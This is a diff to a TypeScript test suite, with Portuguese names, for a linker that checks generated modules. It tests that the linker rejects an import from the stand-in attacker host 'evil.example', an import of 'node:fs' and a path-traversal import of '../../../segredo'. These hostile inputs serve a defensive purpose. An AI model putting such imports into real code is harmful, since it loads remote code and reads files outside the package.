@@ -37,11 +37,11 @@ describe("execução dos módulos gerados", () => {
   });
   it("recusa importação fora do pacote e código que não compila", () => {
     const f = files();
-    const bad = linkSoftware({ ...f, "modules/vendas/View.tsx": `import x from "https://evil.example/x.js";\nimport fs from "node:fs";\nexport const View = () => null;` }, transpile);
+    const bad = linkSoftware({ ...f, "modules/vendas/View.tsx": `import x from "https://evil.example/x.js";\nimport fs from "node:fs";\nexport const View = () => [x, fs];` }, transpile);
     expect("errors" in bad && bad.errors).toHaveLength(2);
     const broken = linkSoftware({ ...f, "modules/vendas/View.tsx": "export const View = () => <div>;" }, transpile);
     expect("errors" in broken && broken.errors[0]).toContain("modules/vendas/View.tsx");
-    const up = linkSoftware({ ...f, "modules/vendas/View.tsx": `import x from "../../../segredo";\nexport const View = () => null;` }, transpile);
+    const up = linkSoftware({ ...f, "modules/vendas/View.tsx": `import x from "../../../segredo";\nexport const View = () => x;` }, transpile);
     expect("errors" in up).toBe(true);
   });
   it("monta um documento fechado, sem rede", () => {
